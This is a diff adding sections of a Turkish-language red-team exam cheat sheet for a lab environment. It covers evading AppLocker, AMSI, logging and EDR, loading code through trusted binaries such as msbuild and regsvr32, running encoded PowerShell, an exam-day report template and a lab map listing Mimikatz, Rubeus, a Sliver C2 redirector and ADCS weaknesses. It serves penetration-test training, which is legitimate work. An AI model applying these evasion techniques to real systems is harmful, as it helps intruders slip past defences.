+      <tr><td>SRP / AppLocker</td><td>Allowlist dışı exe/script çalıştırma</td><td>System32 allowlist (LOLBin), kütüphane/DLL, yetkili dizin, imzalı binary</td></tr>
+      <tr><td>CLM (Constrained Language)</td><td>Add-Type, arbitrary .NET, bazı cmdlet'ler</td><td>Proxy fonksiyonlar, JEA rol yetenekleri, allowlisted cmdlet parametreleri</td></tr>
+      <tr><td>AMSI</td><td>PowerShell/VBScript/JS içerik taraması</td><td>Bypass araştırması; obfuscation; imzalı binary loader</td></tr>
+      <tr><td>ScriptBlockLogging / Transcription</td><td>Komut ve çıktıların loglanması</td><td>Log farkındalığı; sadece gerekli komut; alternatif execution yolları</td></tr>
+      <tr><td>Defender / EDR</td><td>İmza, davranış, bellek</td><td>Tool modifikasyonu, imzasız/custom binary, in-memory .NET, test-önce doğrula</td></tr>
+    </table>
+    <div class="tool-block">
+      <div class="tool-label primary"><span class="tool-dot"></span>JEA / CLM kontrolleri</div>
+      <pre># JEA endpoint kullanımı
+$cred = Get-Credential
+Enter-PSSession -ComputerName DC_IP -ConfigurationName JEA_NAME -Credential $cred
+Invoke-Command -ComputerName DC_IP -ConfigurationName JEA_NAME -Credential $cred -ScriptBlock { Get-Command }
+
+# CLM / ortam kontrolleri
+$ExecutionContext.SessionState.LanguageMode
+Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging'
+Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\PowerShell\Transcription'
+Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\Safer\CodeIdentifiers'</pre>
+    </div>
+    <div class="tool-block">
+      <div class="tool-label secondary"><span class="tool-dot"></span>.NET / in-memory</div>
+      <pre># System32 .NET derleyici (allowlist içi)
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /out:C:\Temp\t.exe C:\Temp\t.cs
+# Yetkili binary ile .NET yükleme örnekleri: installutil.exe, msbuild.exe, regsvr32.exe
+# Base64 PowerShell (execution policy bypass)
+powershell -NoProfile -EncodedCommand &lt;BASE64_UTF16LE&gt;</pre>
+    </div>
+  </div>
+</div>
+
+<!-- EXAM DAY -->
+<div class="section" id="exam">
+  <div class="section-header">
+    <div class="section-icon">⏱️</div>
+    <div>
+      <span class="section-tag">10 — Exam Day Playbook</span>
+      <h2>Sınav Günü: Zaman, Kanıt ve Rapor</h2>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">EXAM-1</span> Sınav Kontrol Listesi</div>
+    <div class="flow-grid">
+      <div class="flow-step"><b>İlk 10 dk</b><br>Kapsam/notları oku; hedef listesi ve iletişim/başlangıç kullanıcısını doğrula.</div>
+      <div class="flow-step"><b>Keşif</b><br>Host + ağ + AD haritası; not dosyanı aç; evidence dizinini oluştur.</div>
+      <div class="flow-step if"><b>Her 30 dk</b><br>Üç hedef belirle: ne deneyeceğim, hangi kanıtı alacağım, tıkanırsam ne yapacağım.</div>
+      <div class="flow-step win"><b>Son 30 dk</b><br>Yeni deneme başlatma; kanıtları düzenle, flag'leri doğrula, raporla.</div>
+    </div>
+    <div class="tool-block">
+      <div class="tool-label primary"><span class="tool-dot"></span>Rapor iskeleti</div>
+      <pre># Finding: Kısa başlık
+- Etkilenen: host / servis / hesap
+- Önkoşul: gereken yetki / koşul
+- Adım adım: komut + çıktı (evidence/...)
+- Etki: ne kazandım? (user/DA/flag)
+- Neden çalıştı: zayıf yapılandırma
+- Öneri: nasıl kapatılır?
+- Not: başarısız denemeler ve nedenleri</pre>
+    </div>
+    <div class="protip">
+      <div class="protip-label">Pro Tip</div>
+      <p>Takıldığın yerde panik yapma: mevcut yetkilerini listele, elindeki her credential'ı hangi hedefte kullanabileceğini sor, enum'u tekrarla. Genelde çözüm, daha önce gördüğün ama not almadığın bir çıktının içindedir.</p>
+    </div>
+  </div>
+</div>
+
+<!-- LAB MAP -->
+<div class="section" id="labmap">
+  <div class="section-header">
+    <div class="section-icon">🗺️</div>
+    <div>
+      <span class="section-tag">11 — Lab Quick Map</span>
+      <h2>Bu Lab İçin Hızlı Referans</h2>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">LAB-1</span> Topoloji &amp; Erişim Noktaları</div>
+    <table class="decision-table">
+      <tr><th>Bileşen</th><th>Adres / Yol</th><th>Not</th></tr>
+      <tr><td>Kali</td><td>10.0.2.3</td><td>SSH: host 127.0.0.1:2223 → 10.0.2.3:22</td></tr>
+      <tr><td>DC / WinServer25</td><td>10.0.2.4 / WIN-AHEKOF54CB1.lab.local</td><td>WinRM 5985 Kali'den bloklu; Win11'den erişilebilir</td></tr>
+      <tr><td>Win11</td><td>10.0.2.5 / 10.10.0.5</td><td>Foothold; ikinci NIC LAB-INT pivot</td></tr>
+      <tr><td>InternalMgmt</td><td>http://10.10.0.4:8080/</td><td>Yalnızca pivot ile erişilebilir</td></tr>
+      <tr><td>Staging / araçlar</td><td>http://files.lab.local/tools/</td><td>SharpHound, Rubeus, Seatbelt, Certify, Mimikatz, PowerView, chisel, PrintSpoofer</td></tr>
+      <tr><td>C2 redirector</td><td>c2.lab.local:443 → Sliver 127.0.0.1:8443</td><td>Nginx SNI stream</td></tr>
+      <tr><td>ADCS</td><td>LAB-CA; http://10.0.2.4/certsrv/</td><td>ESC1/ESC15; HTTP 401 NTLM (ESC8)</td></tr>
+      <tr><td>JEA</td><td>JEA-Helpdesk @ DC</td><td>test.user bağlanır; yetkisiz cmdlet reddedilir</td></tr>
+      <tr><td>Final snapshot</td><td>Kali v3 + v4, WinServer v3, Win11 v5</td><td>VirtualBox Manager → Snapshot</td></tr>
+    </table>
+    <div class="mini-note">Bu kart labın kendi hızlı referansıdır; sınavda kullanılacak genel metodoloji için yukarıdaki bölümlere ve 06/07 numaralı Markdown dosyalarına bak.</div>
+  </div>
+</div>
+
+<div style="text-align:center; padding: 40px 0; color: var(--text-dim); font-family: 'Share Tech Mono', monospace; font-size: 11px; letter-spacing: 2px; border-top:1px solid var(--border); margin-top:40px;">
+  ybserin — CRTeamer Advanced Lab &nbsp;|&nbsp; Methodology Cheat Sheet &nbsp;|&nbsp; Offline / AI Yok &nbsp;|&nbsp; v1.0
+</div>
+
+</main>
